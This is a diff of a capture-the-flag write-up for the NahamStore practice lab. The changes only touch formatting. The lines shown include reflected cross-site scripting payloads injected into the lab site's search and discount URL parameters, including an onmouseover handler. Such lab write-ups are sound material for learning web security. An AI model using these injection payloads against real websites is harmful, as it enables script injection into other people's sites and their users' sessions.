@@ -30,7 +30,7 @@ will use this payload over her
 
     http://nahamstore.thm/search?q=';alert(1);//
 
-payload =>';alert(1);//
+payload => ';alert(1);//
 <img width="1599" height="822" alt="3" src="https://github.com/user-attachments/assets/fb28c018-635f-4afc-a320-6b7b56fef42b" />
 
 # 5
@@ -50,9 +50,9 @@ we need to change on letter and have same lenght for c20ad4d76fe97759aa27a0c99bf
 
 # 7
 
-http://nahamstore.thm/product?id=1&added=1&discount=%22onmouseover=%22alert(1)%22
+    http://nahamstore.thm/product?id=1&added=1&discount=%22onmouseover=%22alert(1)%22
 
-=>"onmouseover="alert(1)"
+psyload => "onmouseover="alert(1)"
 
 <img width="1599" height="826" alt="7" src="https://github.com/user-attachments/assets/7fb9cb04-1c7d-4860-ad7f-f52bb8582091" />
 
